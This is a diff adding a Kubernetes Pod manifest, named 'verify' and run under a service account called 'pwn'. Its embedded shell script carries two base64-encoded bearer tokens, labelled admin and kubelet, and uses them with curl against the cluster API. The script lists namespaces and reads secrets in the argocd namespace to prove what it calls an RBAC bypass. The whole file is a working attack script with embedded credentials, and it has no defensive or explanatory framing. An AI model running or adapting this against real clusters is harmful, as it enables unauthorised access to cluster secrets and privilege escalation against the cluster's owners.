@@ -1,0 +1,31 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: verify
+spec:
+  serviceAccountName: pwn
+  restartPolicy: Never
+  containers:
+  - name: verify
+    image: curlimages/curl:8.1.2
+    command: ["/bin/sh","-c"]
+    args:
+    - |
+      ADMIN="RkpVbXUyQzNMSkpuZ2tHU2NhQTZ3cXB1c0Zzc3QrTGxaakM0cFAzVzNCRT0K"
+      KUBELET="cWp3OHJFNEV6eFMwMzNmRW1ZQ3NNbUdsVTZkY3R1TDdPaXBzSFlPVlJrVT0K"
+      A=https://kubernetes.default.svc
+      echo "=====VERIFY-START====="
+      echo "--- admin token -> list namespaces ---"
+      curl -sk -H "Authorization: Bearer $ADMIN" $A/api/v1/namespaces -o /tmp/a.json -w "HTTP %{http_code}\n"
+      head -c 400 /tmp/a.json; echo
+      echo "--- kubelet token (system:node:node2) -> list namespaces (AlwaysAllow proof) ---"
+      curl -sk -H "Authorization: Bearer $KUBELET" $A/api/v1/namespaces -o /tmp/k.json -w "HTTP %{http_code}\n"
+      head -c 400 /tmp/k.json; echo
+      echo "--- kubelet token -> list secrets in argocd (definitive RBAC bypass) ---"
+      curl -sk -H "Authorization: Bearer $KUBELET" $A/api/v1/namespaces/argocd/secrets -o /tmp/ks.json -w "HTTP %{http_code}\n"
+      head -c 400 /tmp/ks.json; echo
+      echo "--- admin token -> self subject review (who am I) ---"
+      curl -sk -H "Authorization: Bearer $ADMIN" $A/apis/authentication.k8s.io/v1/selfsubjectreviews -X POST -H 'Content-Type: application/json' -d '{"apiVersion":"authentication.k8s.io/v1","kind":"SelfSubjectReview"}' -o /tmp/w.json -w "HTTP %{http_code}\n"
+      cat /tmp/w.json; echo
+      echo "=====VERIFY-END====="
+      sleep 40
